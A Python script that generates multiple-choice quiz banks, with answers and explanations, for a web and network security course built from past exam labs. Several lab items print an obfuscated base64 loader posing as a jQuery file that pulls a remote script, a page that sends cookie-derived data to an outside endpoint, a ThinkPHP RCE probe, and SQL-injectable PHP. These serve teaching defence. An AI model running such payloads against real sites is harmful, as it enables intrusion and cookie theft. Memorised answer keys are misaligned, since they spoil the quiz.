@@ -1,0 +1,878 @@
+#!/usr/bin/env python3
+
+from __future__ import annotations
+
+import json
+from pathlib import Path
+
+
+ROOT = Path(__file__).resolve().parents[1]
+
+
+def q(
+    question: str,
+    options: list[str],
+    correct: str,
+    explaination: str,
+    origin: str,
+    **extra: object,
+) -> dict[str, object]:
+    if len(options) != 4:
+        raise ValueError(f"Question must have exactly 4 options: {question}")
+    if correct not in options:
+        raise ValueError(f"Correct option must be one of the options: {question}")
+    if len(set(options)) != 4:
+        raise ValueError(f"Options must be unique: {question}")
+    payload = {
+        "question": question,
+        "options": options,
+        "correctOption": correct,
+        "explaination": explaination,
+        "origin": origin,
+    }
+    payload.update(extra)
+    return payload
+
+
+def snippet(*lines: str) -> str:
+    return "\n".join(lines)
+
+
+banks = {
+    "theory": [
+        q(
+            "Which statement best captures the relationship between web fingerprinting and web tracking?",
+            [
+                "Fingerprinting is one technique used for tracking, and tracking is one goal of fingerprinting.",
+                "Tracking is only possible with cookies, not fingerprinting.",
+                "Fingerprinting and tracking are unrelated because one is server-side and the other is client-side.",
+                "Tracking is a defense mechanism while fingerprinting is an attack.",
+            ],
+            "Fingerprinting is one technique used for tracking, and tracking is one goal of fingerprinting.",
+            "The 2019 answer notes say that web fingerprinting is one of the techniques used in web tracking, and that web tracking is one of the goals of web fingerprinting.",
+            "2019 Q1.a.i; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "Which of the following is a server-side fingerprinting feature collected directly from HTTP requests?",
+            [
+                "User-Agent",
+                "Canvas rendering output",
+                "WebGL GPU fingerprint",
+                "Installed browser plugins discovered by JavaScript",
+            ],
+            "User-Agent",
+            "The 2019 answer lists User-Agent, Accept-Language, Accept-Encoding, Content-Language, and Referer as server-side fingerprinting features.",
+            "2019 Q1.a.ii; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "Which of the following is a client-side fingerprinting feature gathered with JavaScript?",
+            [
+                "Canvas rendering",
+                "TLS certificate chain",
+                "HTTP status code",
+                "Source IP address seen by the server",
+            ],
+            "Canvas rendering",
+            "The 2019 answer explicitly lists canvas rendering, DOM properties, navigator properties, plugins, screen size, and WebGL info as JavaScript-side features.",
+            "2019 Q1.a.ii; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "What is the main security purpose of the HSTS header?",
+            [
+                "It enforces HTTPS and helps prevent SSL stripping after the browser has seen the policy.",
+                "It allows any site to embed the page inside an iframe.",
+                "It exposes the certificate public key hash to JavaScript.",
+                "It disables cookies on all subdomains.",
+            ],
+            "It enforces HTTPS and helps prevent SSL stripping after the browser has seen the policy.",
+            "The 2019 answer says Strict-Transport-Security enforces HTTPS and prevents SSL warning override. The cheatsheet also notes the first connection is still special unless preload or similar protection is used.",
+            "2019 Q2.a.i + cheatsheet HSTS notes; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "Which condition is most important for an offline dictionary attack to be practical?",
+            [
+                "The attacker has obtained password hashes or equivalent verifier data to test guesses against.",
+                "The victim forgot to enable JavaScript.",
+                "The site allows unlimited GET requests to the home page.",
+                "The server uses HTTP/2 instead of HTTP/1.1.",
+            ],
+            "The attacker has obtained password hashes or equivalent verifier data to test guesses against.",
+            "The 2019 answer describes an offline dictionary attack as cracking leaked hashed passwords by comparing them against many common password guesses.",
+            "2019 Q2.a.ii; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "Which is the clearest example of an attack against passwordless authentication from the answer key?",
+            [
+                "Intercept the emailed login link or code and use it before it expires.",
+                "Force the user to accept a self-signed TLS certificate.",
+                "Trigger a browser cache refresh on the login page.",
+                "Make the user change their username twice.",
+            ],
+            "Intercept the emailed login link or code and use it before it expires.",
+            "The 2019 answer says one attack is to intercept the email containing the login link and use it quickly, before the link expires.",
+            "2019 Q2.a.ii; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "Which of the following is passive intelligence gathering against a web application?",
+            [
+                "Study the source code without visiting the site.",
+                "Send random input and study the server response.",
+                "Query the DNS server with dig.",
+                "Scan open ports on the target host.",
+            ],
+            "Study the source code without visiting the site.",
+            "Both the 2018 and 2019 answer notes list studying source code without visiting the site as passive gathering, while scans and queries are active.",
+            "2018 Q2.a.i and 2019 Q3.a.i; based mainly on 2018/Answer.txt and 2019/Answer.txt",
+        ),
+        q(
+            "Which of the following is active intelligence gathering against a web application?",
+            [
+                "Send random information and study the services' reactions.",
+                "Read public social media posts about the company.",
+                "Study open-source code used by the target without touching the site.",
+                "Read the site's robots.txt from an archive mirror only.",
+            ],
+            "Send random information and study the services' reactions.",
+            "The student answers classify sending random information to the target and observing responses as active reconnaissance.",
+            "2018 Q2.a.i and 2019 Q3.a.i; based mainly on 2018/Answer.txt and 2019/Answer.txt",
+        ),
+        q(
+            "When SQL injection is exploited successfully, which capability below is directly supported by the 2024 answer?",
+            [
+                "Reading extra information from the SQL server that the user should not normally see.",
+                "Disabling JavaScript in the victim browser.",
+                "Forcing the browser to preload HSTS for unrelated domains.",
+                "Creating a new autonomous system announcement on the Internet.",
+            ],
+            "Reading extra information from the SQL server that the user should not normally see.",
+            "The 2024 answer highlights information disclosure, privilege elevation, tampering, and DoS as realistic SQLi capabilities.",
+            "2024 Q1.a.i; based mainly on 2024/Answer.txt",
+        ),
+        q(
+            "Which source-code mitigation best matches the answer key for SQL injection?",
+            [
+                "Use prepared or parameterized queries.",
+                "Base64-encode the username before storing it.",
+                "Disable CSS on the login page.",
+                "Move the database onto a different subnet only.",
+            ],
+            "Use prepared or parameterized queries.",
+            "The 2024 answer explicitly recommends prepared statements so user input is treated as data rather than part of the SQL command.",
+            "2024 Q1.a.ii; based mainly on 2024/Answer.txt",
+        ),
+        q(
+            "Which source-code mitigation best matches the answer key for command injection?",
+            [
+                "Escape shell arguments and tightly whitelist acceptable input.",
+                "Add a custom favicon to every page.",
+                "Store passwords in localStorage to avoid form posts.",
+                "Turn every POST request into a GET request.",
+            ],
+            "Escape shell arguments and tightly whitelist acceptable input.",
+            "The 2024 answer recommends escaping shell arguments with escapeshellarg() and also mentions blacklists or, better, whitelists for expected input.",
+            "2024 Q1.a.ii; based mainly on 2024/Answer.txt",
+        ),
+        q(
+            "Which source-code mitigation best matches the answer key for remote file inclusion?",
+            [
+                "Maintain a whitelist of acceptable filenames before including them.",
+                "Rely on browser autocomplete to reduce mistakes.",
+                "Set a shorter session timeout only.",
+                "Hide the login form with CSS until the user clicks twice.",
+            ],
+            "Maintain a whitelist of acceptable filenames before including them.",
+            "The 2024 answer shows an allowlist of acceptable filenames before include() is called.",
+            "2024 Q1.a.ii; based mainly on 2024/Answer.txt",
+        ),
+        q(
+            "How does blocking third-party cookies push the tracking ecosystem, according to the 2024 answer notes?",
+            [
+                "Toward more first-party data collection and more fingerprinting.",
+                "Toward abandoning advertising entirely.",
+                "Toward disabling all browser-side storage, including first-party cookies.",
+                "Toward eliminating server-side logging.",
+            ],
+            "Toward more first-party data collection and more fingerprinting.",
+            "The 2024 notes say reduced cross-site tracking pushes advertisers toward first-party data, server-side tracking, and more fingerprinting.",
+            "2024 Q2.a.i; based mainly on 2024/Answer.txt",
+        ),
+        q(
+            "Which comparison between client-side and server-side fingerprinting is closest to the source material?",
+            [
+                "Client-side is richer and more precise but easier to detect or block; server-side is less detailed but always available in requests.",
+                "Server-side always gives more entropy than client-side because it can read GPU state directly.",
+                "Client-side works even when JavaScript is disabled, while server-side stops working over HTTPS.",
+                "They are equally detailed and equally visible to the user.",
+            ],
+            "Client-side is richer and more precise but easier to detect or block; server-side is less detailed but always available in requests.",
+            "Both the 2019 and 2024 notes say JavaScript can gather more unique features, while server-side features are always available but easier to spoof and less detailed.",
+            "2019 Q1.a.ii and 2024 Q2.a.iii; based mainly on 2019/Answer.txt and 2024/Answer.txt",
+        ),
+        q(
+            "Which disclosure model gives the affected party time to patch before the issue is publicly discussed?",
+            [
+                "Responsible disclosure",
+                "Full disclosure",
+                "No disclosure",
+                "Broadcast disclosure",
+            ],
+            "Responsible disclosure",
+            "The 2018 notes say responsible disclosure gives the affected party time to fix the issue before any public release.",
+            "2018 Q4.a.i; based mainly on 2018/Answer.txt",
+        ),
+    ],
+    "lab": [
+        q(
+            "Stage 1 (2020 source review): In 2020/pdo-mysql-cond.php, what vulnerability family is the practical asking you to find?",
+            [
+                "SQL injection",
+                "Command injection",
+                "Cross-site request forgery",
+                "Server-side request forgery",
+            ],
+            "SQL injection",
+            "The 2020 paper explicitly says that prepareCondition in pdo-mysql-cond.php contains a SQL injection vulnerability.",
+            "2020 Q3.b.ii; based mainly on 2020/2020.pdf and 2020/pdo-mysql-cond.php",
+            codeLabel="2020/pdo-mysql-cond.php",
+            codeLanguage="php",
+            codeSnippet=snippet(
+                "public function prepareCondition($field, $condition)",
+                "{",
+                "    $conds = [",
+                "        'eq'   => \"{{field}} = ?\",",
+                "        'from' => \"{{field}} >= ?\",",
+                "        'to'   => \"{{field}} <= ?\",",
+                "    ];",
+                "    ...",
+                "}",
+                "",
+                "protected function _conditionHelper($text, $value, $field)",
+                "{",
+                "    $sql = $this->quoteInto($text, $value);",
+                "    $sql = str_replace('{{field}}', $field, $sql);",
+                "    return $sql;",
+                "}",
+            ),
+        ),
+        q(
+            "Stage 2 (2020 source review): If $field can be attacker-controlled, which code pattern in 2020/pdo-mysql-cond.php is the clearest red flag?",
+            [
+                "str_replace('{{field}}', $field, $sql)",
+                "(string)$condition",
+                "explode(',', $value)",
+                "return $query",
+            ],
+            "str_replace('{{field}}', $field, $sql)",
+            "That line injects the field identifier into the SQL text after quoteInto() has handled only the value side. This is the source-level red flag when field names are not strictly controlled.",
+            "2020 Q3.b.ii; based on 2020/pdo-mysql-cond.php with source-code inference",
+            codeLabel="2020/pdo-mysql-cond.php",
+            codeLanguage="php",
+            codeSnippet=snippet(
+                "protected function _conditionHelper($text, $value, $field)",
+                "{",
+                "    $sql = $this->quoteInto($text, $value);",
+                "    $sql = str_replace('{{field}}', $field, $sql);",
+                "    return $sql;",
+                "}",
+            ),
+        ),
+        q(
+            "Stage 2 (2020 source review): What is the safest fix for the risky dynamic-field pattern in 2020/pdo-mysql-cond.php?",
+            [
+                "Whitelist valid column names server-side and map external names to fixed SQL identifiers before building the query.",
+                "HTML-escape $field before concatenating it into the SQL.",
+                "Base64-encode $field before concatenating it into the SQL.",
+                "Append another AND clause so injected conditions are harder to read.",
+            ],
+            "Whitelist valid column names server-side and map external names to fixed SQL identifiers before building the query.",
+            "Prepared statements are great for values, but SQL identifiers such as column names still need server-side allowlisting or hardcoded mapping.",
+            "2020 Q3.b.ii; based on 2020/pdo-mysql-cond.php plus standard SQLi mitigation knowledge",
+            codeLabel="2020/pdo-mysql-cond.php",
+            codeLanguage="php",
+            codeSnippet=snippet(
+                "protected function _conditionHelper($text, $value, $field)",
+                "{",
+                "    $sql = $this->quoteInto($text, $value);",
+                "    $sql = str_replace('{{field}}', $field, $sql);",
+                "    return $sql;",
+                "}",
+                "",
+                "// Safer approach: map external names to a fixed allowlist of known columns",
+            ),
+        ),
+        q(
+            "Stage 1 (2021 source review): In 2021/db.php.html, which client-controlled form inputs most strongly suggest the backend might let the browser influence query structure?",
+            [
+                "The hidden fields named select and from",
+                "The visible email and password inputs only",
+                "The inline CSS in the head section",
+                "The centered image on the page",
+            ],
+            "The hidden fields named select and from",
+            "The HTML shows hidden parameters called select and from. If a backend trusted those values, the client would be influencing column or table selection.",
+            "2021 Q1.b.i / hidden DB source; based on 2021/db.php.html with source-code inference",
+            codeLabel="2021/db.php.html",
+            codeLanguage="html",
+            codeSnippet=snippet(
+                "<form name=\"login\" action=\"/hidden/db.php\" method=\"post\" accept-charset=\"utf-8\">",
+                "  <input type=\"hidden\" name=\"select\" value=\"username\">",
+                "  <input type=\"hidden\" name=\"from\" value=\"users\">",
+                "  <input type=\"email\" name=\"email\" placeholder=\"name@cybersec.fun\">",
+                "  <input type=\"password\" name=\"password\" placeholder=\"password\">",
+                "</form>",
+            ),
+        ),
+        q(
+            "Stage 2 (2021 source review): If 2021/db.php.html's hidden select/from fields were trusted by the server, what is the best fix?",
+            [
+                "Ignore client-supplied table or column selectors and hardcode or whitelist them on the server.",
+                "Move the hidden inputs below the password field.",
+                "Rename the hidden inputs to x and y.",
+                "Switch the form method from POST to GET.",
+            ],
+            "Ignore client-supplied table or column selectors and hardcode or whitelist them on the server.",
+            "Hidden inputs are still attacker-controlled inputs. Server-side query structure should be fixed or validated against a strict allowlist, not trusted because the field is hidden in HTML.",
+            "2021 hidden DB source; based on 2021/db.php.html with secure-design inference",
+            codeLabel="2021/db.php.html",
+            codeLanguage="html",
+            codeSnippet=snippet(
+                "<input type=\"hidden\" name=\"select\" value=\"username\">",
+                "<input type=\"hidden\" name=\"from\" value=\"users\">",
+                "",
+                "<!-- Hidden inputs are still fully attacker-controlled from the browser side -->",
+            ),
+        ),
+        q(
+            "Stage 1 (2021 source review): In 2021/nah.fun.html, which browser-side data source is used to construct the malicious payload?",
+            [
+                "document.cookie",
+                "localStorage['csrfToken']",
+                "navigator.userAgent",
+                "window.location.hash",
+            ],
+            "document.cookie",
+            "The source literally starts by splitting document.cookie, then reshapes the result before passing it into atob().",
+            "2021 Q2.b.ii; based mainly on 2021/nah.fun.html",
+            codeLabel="2021/nah.fun.html",
+            codeLanguage="html",
+            codeSnippet=snippet(
+                "b=document.cookie.split('=')[1]+'=';",
+                "if (/^17\\./.test('31.14.251.27')){b(b=b.slice(2))};",
+                "b=b.slice(0,-2);",
+                "open('https://cybersec.fun/setup.cgi?'+atob(b));",
+            ),
+        ),
+        q(
+            "Stage 2 (2021 source review): What attack pattern is 2021/nah.fun.html using when it calls open('https://cybersec.fun/setup.cgi?'+atob(b))?",
+            [
+                "It uses the visitor browser to send a forged request to a third-party endpoint.",
+                "It performs local file inclusion inside the same origin.",
+                "It upgrades a plain HTTP page to HTTPS with HSTS.",
+                "It does BGP hijacking from inside the browser.",
+            ],
+            "It uses the visitor browser to send a forged request to a third-party endpoint.",
+            "The page weaponizes the visitor browser to trigger an action against cybersec.fun. That is the practical shape of a CSRF-style attack against a third-party service.",
+            "2021 Q2.b.ii; based mainly on 2021/nah.fun.html with minimal course-knowledge fill",
+            codeLabel="2021/nah.fun.html",
+            codeLanguage="html",
+            codeSnippet=snippet(
+                "<script>",
+                "b=document.cookie.split('=')[1]+'=';",
+                "if (/^17\\./.test('31.14.251.27')){b(b=b.slice(2))};",
+                "b=b.slice(0,-2);",
+                "</script>",
+                "<script>",
+                "open('https://cybersec.fun/setup.cgi?'+atob(b));",
+                "</script>",
+            ),
+        ),
+        q(
+            "Stage 2 (2021 source review): Which server-side defense most directly stops the forged setup.cgi request from being accepted?",
+            [
+                "Require a validated CSRF token for the state-changing action.",
+                "Add a larger image above the form.",
+                "Disable gzip compression on the response.",
+                "Expose the admin email address in the footer.",
+            ],
+            "Require a validated CSRF token for the state-changing action.",
+            "A per-request or per-session CSRF token is the standard source-code defense when a malicious page can otherwise cause the victim browser to submit a valid-looking action.",
+            "2021 Q2.b.ii; based on 2021/nah.fun.html plus standard CSRF defense knowledge",
+            codeLabel="2021/nah.fun.html",
+            codeLanguage="html",
+            codeSnippet=snippet(
+                "open('https://cybersec.fun/setup.cgi?'+atob(b));",
+                "",
+                "// If the target action accepts ambient cookies alone,",
+                "// a CSRF token check is the direct server-side fix.",
+            ),
+        ),
+        q(
+            "Stage 1 (2021 source review): Looking at 2021/jquery-v331.js, what is the most useful first step to understand the one-line script?",
+            [
+                "Base64-decode the string stored in a using atob(a) or base64 -d.",
+                "Minify the file further to remove whitespace.",
+                "Replace every quote with a backtick.",
+                "Convert every variable name to uppercase.",
+            ],
+            "Base64-decode the string stored in a using atob(a) or base64 -d.",
+            "The source packs its next-stage script inside the base64 string assigned to a. The fastest way to understand it is to decode that string first.",
+            "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+            codeLabel="2021/jquery-v331.js",
+            codeLanguage="javascript",
+            codeSnippet=snippet(
+                "a=\"LyogZ29vZCBzdGFydCwga2VlcCBnb2luZy4uLiAqLwoKd2l0aCAoZG9jdW1lbnQpewogICAgdmFyIGU7CiAgICBlID0gY3JlYXRlRWxlbWVudCgnXHg3M1x4NjNceDcyXHg2OVx4NzBceDc0Jyk7CiAgICBlLnNldEF0dHJpYnV0ZSgnXHg3M1x4NzJceDYzJywnXHg2OFx4NzRceDc0XHg3MFx4NzNceDNhXHgyZlx4MmZceDZlXHg2MVx4NjhceDJlXHg2Nlx4NzVceDZlXHgyZlx4NzFceDMyXHg2Mlx4NjlceDJlXHg2YVx4NzMnKTsKICAgIGJvZHkuYXBwZW5kQ2hpbGQoZSk7Cn0K\";",
+                "((b=atob(a),()=>1).__proto__.constructor(b))(delete b)",
+            ),
+        ),
+        q(
+            "Stage 2 (2021 source review): Once decoded, what does 2021/jquery-v331.js actually do?",
+            [
+                "It injects a script element that loads https://nah.fun/q2bi.js.",
+                "It hashes every cookie and stores the hashes in localStorage.",
+                "It opens a WebSocket to localhost:22.",
+                "It rewrites the whole page into a login form.",
+            ],
+            "It injects a script element that loads https://nah.fun/q2bi.js.",
+            "The decoded payload creates a script tag and sets its src to https://nah.fun/q2bi.js, exactly as noted in the student answer.",
+            "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+            codeLabel="2021/jquery-v331.js (decoded)",
+            codeLanguage="javascript",
+            codeSnippet=snippet(
+                "/* good start, keep going... */",
+                "",
+                "with (document){",
+                "    var e;",
+                "    e = createElement('script');",
+                "    e.setAttribute('src','https://nah.fun/q2bi.js');",
+                "    body.appendChild(e);",
+                "}",
+            ),
+        ),
+        q(
+            "Stage 1 (2021 source review): What role does 2021/jquery-v331.js play in the attack chain?",
+            [
+                "It is a loader or stager that fetches the next malicious script.",
+                "It is a parameterized SQL query helper.",
+                "It is a SameSite cookie defense shim.",
+                "It is a web server log scrubber.",
+            ],
+            "It is a loader or stager that fetches the next malicious script.",
+            "The decoded code does not complete the whole attack itself. Its immediate job is to pull in another remote script, which makes it a classic loader or stager.",
+            "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+            codeLabel="2021/jquery-v331.js (decoded)",
+            codeLanguage="javascript",
+            codeSnippet=snippet(
+                "with (document){",
+                "    var e;",
+                "    e = createElement('script');",
+                "    e.setAttribute('src','https://nah.fun/q2bi.js');",
+                "    body.appendChild(e);",
+                "}",
+            ),
+        ),
+        q(
+            "Stage 1 (2020 network lab): In 2020/capture.txt, what technique most likely hides the service on 10.39.26.150?",
+            [
+                "Port knocking",
+                "DNSSEC validation",
+                "HSTS preload",
+                "Blind SQL injection",
+            ],
+            "Port knocking",
+            "The 2020 student notes repeatedly point to port knocking as the way the hidden service is exposed only after the right sequence of probes.",
+            "2020 Q1.b.ii; based mainly on 2020/Answer.txt plus 2020/capture.txt",
+            codeLabel="2020/capture.txt",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "2020-04-29 17:59:25.408706 IP 10.39.26.13:33694 > 10.39.26.150:80: Flags [S], length 0",
+                "2020-04-29 17:59:30.361099 IP 10.39.26.13:47725 > 10.39.26.150:1352: Flags [S], length 0",
+                "2020-04-29 17:59:32.329186 IP 10.39.26.13:47728 > 10.39.26.150:1352: Flags [S], length 0",
+                "2020-04-29 17:59:35.781547 IP 10.39.26.13:33699 > 10.39.26.150:80: Flags [S], length 0",
+                "2020-04-29 17:59:39.289298 IP 10.39.26.13:43387 > 10.39.26.150:80: Flags [S], length 0",
+                "2020-04-29 17:59:39.289548 IP 10.39.26.150:80 > 10.39.26.13:43387: Flags [S.], length 0",
+            ),
+        ),
+        q(
+            "Stage 2 (2020 network lab): Which traffic pattern from 2020/capture.txt is the strongest clue that port knocking is being used?",
+            [
+                "A run of SYN probes to 80, 1352, 1352, 80 that get resets before a later connection succeeds.",
+                "A single DNS query to an unregistered domain.",
+                "A GET request for /feedback.php returning 404.",
+                "Large downloads of images from a local web server.",
+            ],
+            "A run of SYN probes to 80, 1352, 1352, 80 that get resets before a later connection succeeds.",
+            "The 2020 answer specifically calls out a repeated knock sequence with resets, followed by a successful SYN-ACK, as the tell for port knocking.",
+            "2020 Q1.b.ii; based mainly on 2020/Answer.txt plus 2020/capture.txt",
+            codeLabel="2020/capture.txt",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "2020-04-29 17:59:25.408706 IP 10.39.26.13:33694 > 10.39.26.150:80: Flags [S], length 0",
+                "2020-04-29 17:59:25.408789 IP 10.39.26.150:80 > 10.39.26.13:33694: Flags [R.], length 0",
+                "2020-04-29 17:59:30.361099 IP 10.39.26.13:47725 > 10.39.26.150:1352: Flags [S], length 0",
+                "2020-04-29 17:59:30.361100 IP 10.39.26.150:1352 > 10.39.26.13:47725: Flags [R.], length 0",
+                "2020-04-29 17:59:32.329186 IP 10.39.26.13:47728 > 10.39.26.150:1352: Flags [S], length 0",
+                "2020-04-29 17:59:35.781547 IP 10.39.26.13:33699 > 10.39.26.150:80: Flags [S], length 0",
+                "2020-04-29 17:59:39.289548 IP 10.39.26.150:80 > 10.39.26.13:43387: Flags [S.], length 0",
+            ),
+        ),
+        q(
+            "Stage 1 (2020 domain lab): Which domain in 2020/domains.txt is the clearest typosquatted APT candidate?",
+            [
+                "google-ana1ytics.com",
+                "accounts.google.it",
+                "mozilla.org",
+                "khanacademy.org",
+            ],
+            "google-ana1ytics.com",
+            "The 2020 notes list google-ana1ytics.com among the suspicious attacker-controlled domains, and the name swaps an l for a 1 to mimic analytics.",
+            "2020 Q1.b.i; based mainly on 2020/Answer.txt plus 2020/domains.txt",
+            codeLabel="2020/domains.txt",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "a.doulbeclick.org",
+                "apple-iclouds.net",
+                "google-ana1ytics.com",
+                "micr0soft.org",
+                "microsoftazuread-sso.com",
+            ),
+        ),
+        q(
+            "Stage 2 (2020 domain lab): Why is google-ana1ytics.com such a strong practical indicator of attacker infrastructure?",
+            [
+                "It imitates a trusted brand with a one-character typo that blends into normal traffic.",
+                "It uses HTTPS, which only attackers use for command-and-control.",
+                "It is too short to be a legitimate domain.",
+                "It ends in .com, which no enterprise should trust.",
+            ],
+            "It imitates a trusted brand with a one-character typo that blends into normal traffic.",
+            "The 2020 notes emphasize that attacker domains should evade detection and look plausible. This one impersonates Google Analytics with a subtle 1-for-l substitution.",
+            "2020 Q1.b.i; based mainly on 2020/Answer.txt plus 2020/domains.txt",
+            codeLabel="2020/domains.txt",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "google-ana1ytics.com",
+                "accounts.google.it",
+                "mozilla.org",
+                "khanacademy.org",
+            ),
+        ),
+        q(
+            "Stage 1 (2021 log lab): In 2021/ssl-access.log, which log entry most clearly shows a ThinkPHP remote-code-execution probe?",
+            [
+                "ID 9",
+                "ID 20",
+                "ID 41",
+                "ID 86",
+            ],
+            "ID 9",
+            "The 2021 answer key explicitly flags ID 9 and links it to the well-known ThinkPHP invoke-function RCE pattern.",
+            "2021 Q2.a.i; based mainly on 2021/Answer.txt plus 2021/ssl-access.log",
+            codeLabel="2021/ssl-access.log",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "ID: 9 193.27.229.26 331.cybersec.fun - [25/Oct/2020:09:28:19 +0000] \"GET /index.php?s=/Index/\\\\think\\\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=HelloThinkPHP21 HTTP/1.1\" 200 89 \"-\" \"Mozilla/5.0 (...)\"",
+            ),
+        ),
+        q(
+            "Stage 2 (2021 log lab): Once you identify ID 9 as a dynamic-function-invocation probe, what server-side fix best matches the attack?",
+            [
+                "Remove or patch endpoints that let user input select server-side function calls.",
+                "Add more PDF files so the probe is buried in normal traffic.",
+                "Rename the robots.txt file to robots2.txt.",
+                "Expose more framework version details for transparency.",
+            ],
+            "Remove or patch endpoints that let user input select server-side function calls.",
+            "ID 9 tries to invoke application functions through request parameters. The relevant fix is to patch or remove that dangerous dynamic invocation behavior at the source.",
+            "2021 Q2.a.i; based mainly on 2021/Answer.txt plus 2021/ssl-access.log",
+            codeLabel="2021/ssl-access.log",
+            codeLanguage="text",
+            codeSnippet=snippet(
+                "ID: 9 193.27.229.26 331.cybersec.fun - [25/Oct/2020:09:28:19 +0000] \"GET /index.php?s=/Index/\\\\think\\\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=HelloThinkPHP21 HTTP/1.1\" 200 89 \"-\" \"Mozilla/5.0 (...)\"",
+                "",
+                "# User-controlled parameters are selecting server-side behavior directly.",
+            ),
+        ),
+    ],
+    "attacktree-stride-style": [
+        q(
+            "Stealing another student's answers from Answerbook via SQL injection belongs to which STRIDE category?",
+            [
+                "Information disclosure",
+                "Repudiation",
+                "Denial of service",
+                "Spoofing",
+            ],
+            "Information disclosure",
+            "The 2020 student answer explicitly labels stealing another student's answers through SQL injection as Information disclosure.",
+            "2020 Q2.a.i; based mainly on 2020/Answer.txt",
+        ),
+        q(
+            "Deleting another student's answers just before the deadline belongs to which STRIDE category?",
+            [
+                "Tampering",
+                "Spoofing",
+                "Repudiation",
+                "Elevation of privilege",
+            ],
+            "Tampering",
+            "The 2020 answer uses deletion of another student's answers as a textbook Tampering example.",
+            "2020 Q2.a.i; based mainly on 2020/Answer.txt",
+        ),
+        q(
+            "Taking Answerbook down with a rented botnet during the exam belongs to which STRIDE category?",
+            [
+                "Denial of service",
+                "Repudiation",
+                "Information disclosure",
+                "Elevation of privilege",
+            ],
+            "Denial of service",
+            "The 2020 answer proposes a botnet-driven DDoS against Answerbook as the new Internet-era Denial of service threat.",
+            "2020 Q2.a.ii; based mainly on 2020/Answer.txt",
+        ),
+        q(
+            "Using SQL injection to acquire admin logins and then install a backdoor belongs to which STRIDE category?",
+            [
+                "Elevation of privilege",
+                "Repudiation",
+                "Spoofing",
+                "Information disclosure",
+            ],
+            "Elevation of privilege",
+            "The 2019 answer says that using SQL injection to obtain admin logins and backdoor access is an Elevation of privilege threat.",
+            "2019 Q3.a.ii; based mainly on 2019/Answer.txt",
+        ),
+        q(
+            "A malicious browser extension that injects ads or modifies a page without user consent belongs to which STRIDE category?",
+            [
+                "Tampering",
+                "Spoofing",
+                "Information disclosure",
+                "Repudiation",
+            ],
+            "Tampering",
+            "The 2018 notes say a browser extension that modifies page DOM contents without consent is a Tampering threat.",
+            "2018 Q2.a.ii; based mainly on 2018/Answer.txt",
+        ),
+        q(
+            "In the 2022 attack tree for obtaining credit-card details, which option is one valid high-level route from the student answer?",
+            [
+                "Gain access to the database",
+                "Deploy HSTS preload everywhere",
+                "Rotate web server logs",
+                "Tighten CSS selectors",
+            ],
+            "Gain access to the database",
+            "The 2022 attack tree answer includes branches such as keylogging, gaining database access, and intercepting requests between user and site.",
+            "2022 Q1.a.i; based mainly on 2022/Answer.txt",
+        ),
+        q(
+            "In the 2023 ransomware threat analysis, the victim pretending to have paid the ransom maps to which STRIDE category?",
+            [
+                "Spoofing",
+                "Tampering",
+                "Repudiation",
+                "Information disclosure",
+            ],
+            "Spoofing",
+            "The 2023 answer says the victim can spoof sending money to the attacker, making this a Spoofing threat to the malware's process.",
+            "2023 Q2.a.ii; based mainly on 2023/Answer.txt",
+        ),
+        q(
+            "In the 2023 ransomware threat analysis, antivirus detecting and blocking the malware maps to which STRIDE category?",
+            [
+                "Denial of service",
+                "Information disclosure",
+                "Spoofing",
+                "Repudiation",
+            ],
+            "Denial of service",
+            "The 2023 answer explicitly labels operating-system detection of the ransomware as a Denial of service threat against the malware.",
+            "2023 Q2.a.ii; based mainly on 2023/Answer.txt",
+        ),
+        q(
+            "In the 2023 ransomware attack tree, which step sits under the goal of receiving payment from the victim?",
+            [
+                "Set up an anonymous payment channel such as a Bitcoin wallet",
+                "Enable browser autoplay for video ads",
+                "Rotate TLS certificates every five minutes",
+                "Publish the malware source code on a code hosting site",
+            ],
+            "Set up an anonymous payment channel such as a Bitcoin wallet",
+            "The 2023 attack tree includes setting up an anonymous payment channel under the branch for receiving payment from the victim.",
+            "2023 Q2.a.i; based mainly on 2023/Answer.txt",
+        ),
+    ],
+    "generated": [
+        q(
+            "On a modern Linux system, which file is the standard place for password hashes rather than plaintext passwords?",
+            [
+                "/etc/shadow",
+                "/etc/hosts",
+                "/var/log/auth.log",
+                "/boot/grub/grub.cfg",
+            ],
+            "/etc/shadow",
+            "The cheatsheet notes that Linux historically used /etc/passwd for plaintext passwords but now uses /etc/shadow for protected password data.",
+            "Cheatsheet 2024 authentication section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Why does adding a random salt to password hashing help defenders?",
+            [
+                "It makes large precomputed rainbow tables far less useful across accounts.",
+                "It lets the server decrypt the password later without knowing the hash.",
+                "It guarantees users will choose stronger passwords.",
+                "It prevents every online brute-force attempt automatically.",
+            ],
+            "It makes large precomputed rainbow tables far less useful across accounts.",
+            "The cheatsheet says salts are random values added before hashing so attackers cannot cheaply reuse precomputed hash dictionaries at scale.",
+            "Cheatsheet 2024 authentication section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "Which HTTP header lets a site control how much referrer information gets sent to other pages?",
+            [
+                "Referrer-Policy",
+                "Strict-Transport-Security",
+                "X-Frame-Options",
+                "Upgrade-Insecure-Requests",
+            ],
+            "Referrer-Policy",
+            "The cheatsheet explicitly calls out Referrer-Policy as the mechanism to control whether and how the Referrer header is sent.",
+            "Cheatsheet 2024 web security headers section; based mainly on [MilkSoc] Network & Web Security Cheatsheet (2024).pdf",
+        ),
+        q(
+            "What is the classic weakness of relying on HSTS alone, without preload or another first-visit protection?",
+            [
+                "The very first connection can still be SSL stripped before the browser learns the policy.",
+                "It allows the browser to embed the page in any iframe.",
